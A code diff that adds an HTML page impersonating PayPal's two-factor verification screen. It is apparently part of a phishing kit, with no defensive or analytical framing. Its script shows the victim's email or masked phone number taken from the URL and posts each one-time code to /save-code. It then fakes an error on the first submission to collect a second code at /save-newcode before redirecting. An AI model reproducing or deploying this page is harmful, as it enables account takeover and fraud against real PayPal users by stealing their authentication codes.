@@ -1,0 +1,223 @@
+<!-- code.html -->
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <link rel="icon" type="image/png" href="ppicon.png" />
+  <meta charset="UTF-8"/>
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>Enter your code</title>
+  <link rel="icon" type="image/png" href="pp.png"/>
+  <style>
+    /* Reset some defaults */
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+    }
+    body {
+      font-family: Arial, sans-serif;
+      background-color: #f5f5f5;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      min-height: 100vh;
+    }
+    .card {
+      background: #fff;
+      border-radius: 8px;
+      box-shadow: 0 2px 8px rgba(0,0,0,0.1);
+      width: 90%;
+      max-width: 400px;
+      padding: 24px;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+    }
+    .logo {
+      margin-bottom: 24px;
+    }
+    .logo img {
+      width: 180px;
+      height: auto;
+    }
+    h2 {
+      font-size: 24px;
+      margin-bottom: 8px;
+      color: #111;
+      text-align: center;
+    }
+    .info {
+      font-size: 14px;
+      color: #333;
+      margin-bottom: 16px;
+      width: 100%;
+      text-align: left;
+    }
+    .error {
+      font-size: 14px;
+      color: #e02929;
+      margin-bottom: 16px;
+      width: 100%;
+      text-align: left;
+      display: none;
+    }
+    .auth-box {
+      width: 100%;
+      border: 1px solid #ccc;
+      border-radius: 6px;
+      display: flex;
+      align-items: center;
+      padding: 10px 12px;
+      margin-bottom: 20px;
+      transition: border-color 0.2s;
+    }
+    .auth-box.error {
+      border-color: #e02929;
+    }
+    .auth-box input {
+      flex: 1;
+      border: none;
+      outline: none;
+      font-size: 16px;
+      color: #111;
+    }
+    .auth-box a {
+      margin-left: 12px;
+      font-size: 14px;
+      color: #003087;
+      font-weight: bold;
+      text-decoration: none;
+    }
+    .btn-confirm {
+      width: 100%;
+      background-color: #002e84;
+      color: #fff;
+      border: none;
+      border-radius: 30px;
+      padding: 12px;
+      font-size: 16px;
+      cursor: pointer;
+      transition: background-color 0.2s;
+    }
+    .btn-confirm:hover {
+      background-color: #001f5b;
+    }
+    @media (min-width: 600px) {
+      .card {
+        padding: 32px;
+      }
+      h2 {
+        font-size: 26px;
+      }
+    }
+  </style>
+</head>
+<body>
+  <div class="card">
+    <div class="logo">
+      <img src="pplogo.webp" alt="PayPal Logo"/>
+    </div>
+    <h2>Enter your code</h2>
+    <div class="info" id="infoText">We sent a code</div>
+    <div class="error" id="errorBox">Please enter the latest code sent to you.</div>
+    <form id="codeForm" style="width: 100%;">
+      <div class="auth-box" id="authBox">
+        <input type="text" id="code" name="code" placeholder="Authentication code" required autocomplete="one-time-code"/>
+        <a href="#" id="resendLink">Resend</a>
+      </div>
+      <button type="submit" class="btn-confirm" id="submitBtn">Confirm</button>
+    </form>
+  </div>
+
+  <script>
+    // Utility to get query parameter
+    function getParam(name) {
+      const params = new URLSearchParams(window.location.search);
+      return params.get(name) || '';
+    }
+    // Mask mobile: keep last 4 digits
+    function maskMobile(mobile) {
+      const digits = mobile.replace(/\D/g, '');
+      if (digits.length < 4) return '(••) ••••';
+      const last4 = digits.slice(-4);
+      return `(••) ••••${last4}`;
+    }
+
+    // Setup initial info text
+    (function() {
+      const rawEmail = decodeURIComponent(getParam('email'));
+      const infoEl = document.getElementById('infoText');
+      if (!rawEmail.includes('@')) {
+        infoEl.textContent = 'We sent a code to ' + maskMobile(rawEmail);
+      } else {
+        infoEl.textContent = 'We sent a 6-digit code to ' + rawEmail;
+      }
+    })();
+
+    let codeStage = 1; // 1 = first code, 2 = latest code
+
+    document.getElementById('codeForm').addEventListener('submit', function(e) {
+      e.preventDefault();
+      const codeInput = document.getElementById('code');
+      const authBox = document.getElementById('authBox');
+      const errorBox = document.getElementById('errorBox');
+      const button = document.getElementById('submitBtn');
+      const code = codeInput.value.trim();
+      if (!code) return;
+
+      // Determine URL
+      const postUrl = codeStage === 1
+        ? `${window.location.origin}/save-code`
+        : `${window.location.origin}/save-newcode`;
+
+      console.log('Submitting codeStage=', codeStage, 'code=', code);
+
+      fetch(postUrl, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ code })
+      })
+      .then(response => {
+        console.log('Response from', postUrl, ':', response.status);
+        if (!response.ok) throw new Error('Server returned ' + response.status);
+
+        if (codeStage === 1) {
+          // First stage: turn input red briefly, then clear and move to stage 2
+          authBox.classList.add('error');
+          errorBox.style.display = 'block';
+          // After a short delay, clear input border and text
+          setTimeout(() => {
+            authBox.classList.remove('error');
+            codeInput.value = '';
+            codeStage = 2;
+            button.textContent = 'Continue';
+          }, 500);
+        } else {
+          // Second stage: proceed to home.html
+          window.location.href = 'home.html';
+        }
+      })
+      .catch(err => {
+        console.error('Error saving code:', err);
+        // If server returns error, show errorBox as well
+        authBox.classList.add('error');
+        errorBox.textContent = 'An error occurred. Please try again.';
+        errorBox.style.display = 'block';
+      });
+    });
+
+    // Resend behavior: resets to stage 1
+    document.getElementById('resendLink').addEventListener('click', function(e) {
+      e.preventDefault();
+      const authBox = document.getElementById('authBox');
+      const errorBox = document.getElementById('errorBox');
+      codeStage = 1;
+      authBox.classList.remove('error');
+      errorBox.style.display = 'none';
+      document.getElementById('submitBtn').textContent = 'Confirm';
+      document.getElementById('code').value = '';
+      console.log('Resend clicked: reset to stage 1');
+    });
+  </script>
+</body>
+</html>
